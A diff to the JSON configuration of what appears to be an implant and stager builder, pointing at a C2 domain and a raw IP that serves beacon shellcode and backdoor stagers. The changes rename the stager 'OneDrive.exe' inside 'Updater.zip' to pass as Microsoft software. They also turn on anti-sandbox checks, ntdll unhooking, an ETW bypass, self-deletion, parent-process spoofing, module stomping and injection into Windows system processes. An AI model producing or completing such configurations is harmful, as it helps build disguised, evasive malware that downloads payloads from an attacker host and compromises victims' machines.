@@ -4,7 +4,7 @@
   "url": "http://172.202.30.12",
   "imp_id": "ThornImp",
   "loader_url": "http://172.202.30.12/shellcode/beacon.bin",
-  "stager_url": "http://172.202.30.12/backdoors/stagers/NewThorn.exe",
+  "stager_url": "http://172.202.30.12/backdoors/stagers/OneDrive.exe",
   "stager_name": "Test",
   "stager_output": "./backdoors/stagers/",
   "lnk_tool_path": "/Users/dlewis/tools/lnk-it-up",
@@ -20,14 +20,16 @@
   "c2_url": "https://thornvalley.org",
   "relay_port": 4444,
   "cover_redirect": "https://www.microsoft.com",
-  "stager_filename": "NewThorn.exe",
+  "stager_filename": "OneDrive.exe",
   "implant_filename": "NewGoblin",
   "component_channel": "http_winhttp",
-  "component_evasion": "none",
+  "component_evasion": "anti_sandbox_hammer,ntdll_unhook,etw_hwbp,self_delete",
   "component_evasion_note": "comma-separated to combine, e.g. amsi_etw_patch,anti_debug",
   "component_execution": "os_shell",
-  "component_stager": "direct_exec",
-  "loader_features": [],
+  "component_stager": "ppid_spoof",
+  "loader_features": [
+    "module_stomp"
+  ],
   "inject_candidates": [
     "RuntimeBroker.exe",
     "sihost.exe",
@@ -36,8 +38,11 @@
     "explorer.exe"
   ],
   "inject_candidates_note": "priority-ordered list used by the dynamic_inject stager; set component_stager to dynamic_inject to activate",
-  "zip_filename": "NewThorn.zip",
-  "zip_stager_name": "ThornST.exe",
-  "stager_inject_target": "C:\\Windows\\System32\\RuntimeBroker.exe",
-  "stager_ppid_proc": "explorer.exe"
+  "zip_filename": "Updater.zip",
+  "zip_stager_name": "OneDrive.exe",
+  "stager_inject_target": "C:\\Windows\\system32\\RuntimeBroker.exe",
+  "stager_ppid_proc": "explorer.exe",
+  "component_stager_inject": "module_stomp",
+  "component_stager_crypto": "aes_256_cbc",
+  "build_location": "local"
 }
